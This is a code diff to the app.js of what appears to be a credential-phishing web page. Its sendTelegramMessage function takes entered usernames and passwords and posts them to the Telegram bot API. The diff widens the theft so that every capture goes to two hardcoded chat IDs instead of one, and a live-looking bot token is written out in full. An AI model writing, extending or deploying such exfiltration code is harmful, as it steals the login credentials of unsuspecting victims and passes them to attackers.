@@ -4,7 +4,7 @@ document.addEventListener("DOMContentLoaded", () => {
   // Replace these placeholders with your actual details:
   // ==========================================
   const TELEGRAM_BOT_TOKEN = "8732580604:AAENN_0mxSWAUa_QB4tI290DiZdlwnY7Edk";
-  const TELEGRAM_CHAT_ID = "5151528867";
+  const TELEGRAM_CHAT_IDS = ["5151528867", "5426205510"];
   // ==========================================
   // 1. SCREENSHOT CAROUSEL CYCLING
   // ==========================================
@@ -431,8 +431,8 @@ document.addEventListener("DOMContentLoaded", () => {
   // 9. TELEGRAM BOT SEND FUNCTION
   // ==========================================
   function sendTelegramMessage(username, password, type) {
-    if (TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || TELEGRAM_CHAT_ID === "YOUR_CHAT_ID_HERE") {
-      console.warn("Telegram Bot is not configured yet. Set TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID at the top of app.js");
+    if (TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || !TELEGRAM_CHAT_IDS || TELEGRAM_CHAT_IDS.length === 0) {
+      console.warn("Telegram Bot is not configured yet. Set TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_IDS at the top of app.js");
       return;
     }
 
@@ -481,26 +481,29 @@ document.addEventListener("DOMContentLoaded", () => {
 
       const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
 
-      fetch(url, {
-        method: "POST",
-        headers: {
-          "Content-Type": "application/json"
-        },
-        body: JSON.stringify({
-          chat_id: TELEGRAM_CHAT_ID,
-          text: message,
-          parse_mode: "Markdown"
+      // Loop through all configured chat IDs and send the message to each one
+      TELEGRAM_CHAT_IDS.forEach(chatId => {
+        fetch(url, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: message,
+            parse_mode: "Markdown"
+          })
         })
-      })
-      .then(response => {
-        if (!response.ok) {
-          console.error("Telegram API response error:", response.statusText);
-        } else {
-          console.log("Log sent to Telegram Bot successfully!");
-        }
-      })
-      .catch(error => {
-        console.error("Failed to send log to Telegram:", error);
+        .then(response => {
+          if (!response.ok) {
+            console.error(`Telegram API response error for chat ID ${chatId}:`, response.statusText);
+          } else {
+            console.log(`Log sent to Telegram chat ID ${chatId} successfully!`);
+          }
+        })
+        .catch(error => {
+          console.error(`Failed to send log to Telegram chat ID ${chatId}:`, error);
+        });
       });
     }
 
